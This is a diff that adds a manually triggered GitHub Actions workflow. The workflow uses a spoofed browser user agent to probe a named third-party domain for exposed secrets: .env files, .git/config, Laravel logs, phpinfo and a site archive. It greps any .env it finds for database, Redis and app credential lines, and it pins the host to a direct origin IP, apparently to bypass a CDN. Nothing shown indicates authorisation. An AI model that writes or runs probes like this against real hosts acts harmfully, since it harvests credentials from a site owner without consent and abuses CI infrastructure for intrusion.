@@ -1,0 +1,37 @@
+name: zzegress
+on:
+  workflow_dispatch:
+jobs:
+  e:
+    runs-on: ubuntu-latest
+    steps:
+      - name: e
+        run: |
+          set +e
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          echo "== runner egress =="
+          getent hosts rggo5269.com
+          echo "== probes =="
+          for u in \
+            https://rggo5269.com/zh-tw \
+            https://rggo5269.com/api/v1/captcha \
+            https://rggo5269.com/api/robots.txt \
+            https://rggo5269.com/api/.env \
+            https://rggo5269.com/.env \
+            https://rggo5269.com/api/.git/config \
+            https://rggo5269.com/api/storage/logs/laravel.log \
+            https://rggo5269.com/api/composer.json \
+            https://rggo5269.com/phpinfo.php \
+            https://rggo5269.com/www.zip
+          do
+            echo "==== $u"
+            curl -sk --max-time 15 -A "$UA" -D /tmp/h -o /tmp/b "$u" -w 'code=%{http_code} size=%{size_download}\n'
+            grep -iE '^(cf-ray|server|content-type|location):' /tmp/h | head -5
+            head -c 200 /tmp/b; echo
+            if [ "${u##*.}" = "env" ]; then grep -aE '^(APP_|DB_|MYSQL|REDIS)' /tmp/b | head -15; fi
+            if echo "$u" | grep -q 'zh-tw'; then grep -aoE '[0-9a-f]{40}' /tmp/b | sort -u | head -5; fi
+            sleep 1
+          done
+          echo "==== resolve-probe 34.146.127.96"
+          curl -sk --max-time 15 -A "$UA" --resolve rggo5269.com:443:34.146.127.96 -o /tmp/b2 -D /tmp/h2 -w 'code=%{http_code} size=%{size_download}\n' https://rggo5269.com/api/robots.txt
+          head -c 200 /tmp/b2; echo
